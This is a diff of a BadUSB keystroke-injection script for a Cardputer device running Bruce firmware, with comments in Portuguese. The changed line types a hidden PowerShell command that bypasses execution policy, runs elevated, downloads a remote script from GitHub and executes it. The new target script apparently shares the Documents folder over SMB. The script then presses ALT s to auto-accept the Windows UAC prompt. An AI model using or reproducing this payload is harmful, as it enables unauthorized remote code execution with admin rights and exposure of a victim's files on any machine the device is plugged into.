@@ -1,5 +1,5 @@
 REM ============================================================
-REM  Compartilhar-DiscoLocal via GitHub (remoto, com perfis)
+REM  Compartilhar-Documentos via GitHub (remoto)
 REM  Bruce / Cardputer ADV - BadUSB
 REM
 REM  Layout: o layout do Bruce precisa ser igual ao layout ativo
@@ -9,12 +9,12 @@ REM    - ou Bruce "English (US)" + Windows English (US)
 REM
 REM  UAC: ALT s em Windows pt-BR ("Sim")
 REM       ALT y em Windows en-US ("Yes")
-REM  Comando: 247 caracteres (limite do Win+R: ~259)
+REM  Comando: 232 caracteres (limite do Win+R: ~259)
 REM ============================================================
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
+STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1)))'"
 ENTER
 DELAY 2500
 ALT s
